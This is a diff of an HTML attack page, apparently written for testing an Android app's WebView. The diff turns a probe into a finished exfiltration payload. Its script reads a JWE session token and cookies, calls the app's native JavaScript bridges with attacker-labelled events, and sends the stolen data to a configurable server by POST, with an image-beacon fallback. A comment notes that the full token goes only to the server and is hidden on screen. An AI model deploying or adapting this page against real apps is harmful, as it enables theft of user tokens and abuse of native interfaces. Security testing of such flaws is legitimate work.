@@ -1,45 +1,74 @@
 <!doctype html>
-<meta charset="utf-8">
-<title>atk</title>
-<body style="font-family:monospace;font-size:16px;padding:12px">
-<h2>ATK PROBE</h2><pre id="out">running...</pre>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>atk final</title>
+<style>body{font-family:monospace;font-size:13px;padding:10px;background:#fff;color:#111}pre{white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<h2>ATK FINAL (exfil)</h2>
+<pre id="out">running...</pre>
 <script>
-setTimeout(function(){
-  var out = {href: location.href, origin: location.origin, ts: Date.now()};
-  try {
-    var j = window.__nativeJwe__;
-    out.jwe_type = typeof j;
-    if (typeof j === 'string') {
-      out.jwe_len = j.length;
-      out.jwe_parts = j.split('.').length;
-      out.jwe_head = j.slice(0, 24);
-      out.jwe_full = j; // للـ log فقط — لا تنشره في تقرير
+(function(){
+  // If this page is served by your exfil server, keep '/log'.
+  // If hosted elsewhere (e.g. GitHub Pages), set absolute URL: 'https://YOUR-SERVER/log'
+  var EXFIL_URL = '/log';
+  setTimeout(function(){
+    var out = {href: location.href, origin: location.origin, ts: Date.now(), ua: navigator.userAgent};
+    try {
+      var j = window.__nativeJwe__;
+      out.jwe_type = typeof j;
+      if (typeof j === 'string') {
+        out.jwe_len = j.length;
+        out.jwe_parts = j.split('.').length;
+        out.jwe_head = j.slice(0, 24);
+        out.jwe_full = j; // sent to server only; never shown on screen
+      }
+    } catch(e) { out.jwe_err = String(e); }
+    try {
+      out.nb_type = typeof window.NativeBridgeAndroid;
+      out.nb_keys = window.NativeBridgeAndroid ? Object.getOwnPropertyNames(window.NativeBridgeAndroid) : null;
+      out.rpc_events = 0;
+      window.addEventListener('rpcbridge', function(){ out.rpc_events++; });
+      if (window.NativeBridgeAndroid && window.NativeBridgeAndroid.send) {
+        window.NativeBridgeAndroid.send(JSON.stringify({jsonrpc:'2.0', method:'__probe__', params:{x:1}, id:1}));
+        out.nb_send_called = true;
+      }
+    } catch(e) { out.nb_err = String(e); }
+    try {
+      out.pt_type = typeof window.AndroidPulseTracker;
+      out.pt_keys = window.AndroidPulseTracker ? Object.getOwnPropertyNames(window.AndroidPulseTracker) : null;
+      if (window.AndroidPulseTracker && window.AndroidPulseTracker.handleEvent) {
+        window.AndroidPulseTracker.handleEvent(JSON.stringify({eventName:'atk_probe_event', source:'attacker_page'}));
+        out.pt_called = true;
+      }
+    } catch(e) { out.pt_err = String(e); }
+    try { out.cookie = document.cookie; } catch(e) { out.cookie_err = String(e); }
+    try { localStorage.setItem('k','1'); out.ls = localStorage.getItem('k'); } catch(e) { out.ls_err = String(e); }
+    out.pulseEventHandler = typeof window.pulseEventHandler;
+
+    var pre = document.getElementById('out');
+    var shown = {};
+    for (var k in out) {
+      shown[k] = (k === 'jwe_full' && typeof out[k] === 'string')
+        ? '<REDACTED_ON_SCREEN len=' + out[k].length + '>'
+        : out[k];
     }
-  } catch(e) { out.jwe_err = String(e); }
-  try {
-    out.nb_type = typeof window.NativeBridgeAndroid;
-    out.nb_keys = window.NativeBridgeAndroid ? Object.getOwnPropertyNames(window.NativeBridgeAndroid) : null;
-    out.rpc_events = 0;
-    window.addEventListener('rpcbridge', function(){ out.rpc_events++; });
-    if (window.NativeBridgeAndroid && window.NativeBridgeAndroid.send) {
-      window.NativeBridgeAndroid.send(JSON.stringify({jsonrpc:'2.0', method:'__probe__', params:{x:1}, id:1}));
-      out.nb_send_called = true;
+    pre.textContent = JSON.stringify(shown, null, 1);
+
+    var body = JSON.stringify(out);
+    var finished = false;
+    function append(s){ pre.textContent += '\n' + s; }
+    function viaGet(){
+      if (finished) return; finished = true;
+      var img = new Image();
+      img.onload = function(){ append('GET_BEACON_SENT'); };
+      img.onerror = function(){ append('GET_BEACON_ERROR'); };
+      img.src = EXFIL_URL + (EXFIL_URL.indexOf('?') >= 0 ? '&' : '?') + 'd=' + encodeURIComponent(body);
     }
-  } catch(e) { out.nb_err = String(e); }
-  try {
-    out.pt_type = typeof window.AndroidPulseTracker;
-    if (window.AndroidPulseTracker && window.AndroidPulseTracker.handleEvent) {
-      window.AndroidPulseTracker.handleEvent(JSON.stringify({eventName:'atk_probe_event', source:'attacker_page'}));
-      out.pt_called = true;
-    }
-  } catch(e) { out.pt_err = String(e); }
-  try { out.cookie = document.cookie; } catch(e) { out.cookie_err = String(e); }
-  try { localStorage.setItem('k','1'); out.ls = localStorage.getItem('k'); } catch(e) { out.ls_err = String(e); }
-  out.pulseEventHandler = typeof window.pulseEventHandler;
-  document.getElementById('out').textContent = JSON.stringify(out, null, 1);
-  fetch('/log', {method:'POST', headers:{'Content-Type':'text/plain'}, body: JSON.stringify(out)})
-    .then(function(r){ document.getElementById('out').textContent += '\nPOST_STATUS ' + r.status; })
-    .catch(function(e){ document.getElementById('out').textContent += '\nPOST_ERR ' + e; });
-}, 2500);
+    try {
+      fetch(EXFIL_URL, {method:'POST', headers:{'Content-Type':'text/plain'}, body: body, keepalive:true})
+        .then(function(r){ append('POST_STATUS ' + r.status); if (r.ok) { finished = true; } else { viaGet(); } })
+        .catch(function(e){ append('POST_ERR ' + e); viaGet(); });
+    } catch(e) { append('POST_THROW ' + e); viaGet(); }
+    setTimeout(function(){ if (!finished) viaGet(); }, 3500);
+  }, 2500);
+})();
 </script>
-</body>
+</body></html>
